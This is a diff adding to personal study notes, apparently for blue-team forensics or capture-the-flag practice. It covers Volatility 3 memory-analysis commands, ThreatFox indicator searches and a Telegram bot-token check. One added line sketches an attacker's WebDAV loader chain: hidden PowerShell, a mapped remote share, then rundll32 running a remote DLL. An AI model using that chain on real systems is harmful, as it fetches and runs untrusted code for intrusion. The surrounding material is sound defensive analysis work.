@@ -71,3 +71,16 @@
 - Query a bot: curl https://api.telegram.org/bot<TOKEN>/getMe   (also /getUpdates)
 - wc -l can be off by 1 if file has no trailing newline -> count what you see.
 - IOCs decay: infra gets taken down (401/404 = dead token). Capture evidence live.
+## Memory forensics — Volatility 3 (more)
+- vol -f dump.dmp windows.pstree              # process tree, find the odd one
+- vol -f dump.dmp windows.cmdline --pid <PID> # command line of a process
+- vol -f dump.dmp windows.getsids --pid <PID> # which user a process runs as
+- Read the Cmd column — it often shows the whole attack
+- Malicious process = the one whose command line holds the attack logic, not helper children (net.exe, conhost)
+- WebDAV loader pattern: powershell -windowstyle hidden ; net use \\IP@PORT\davwwwroot\ ; rundll32 \\...\x.dll,entry
+- rundll32 = LOLBin -> MITRE T1218.011 (System Binary Proxy Execution: Rundll32)
+
+## Threat intel — ThreatFox
+- threatfox.abuse.ch = free IOC database (abuse.ch)
+- search syntax: ioc:<indicator> (e.g. ioc:1.2.3.4), also malware:<family>, md5:/sha256:
+- gives a clean malware-family label tied to an IOC (cleaner than VT aliases)
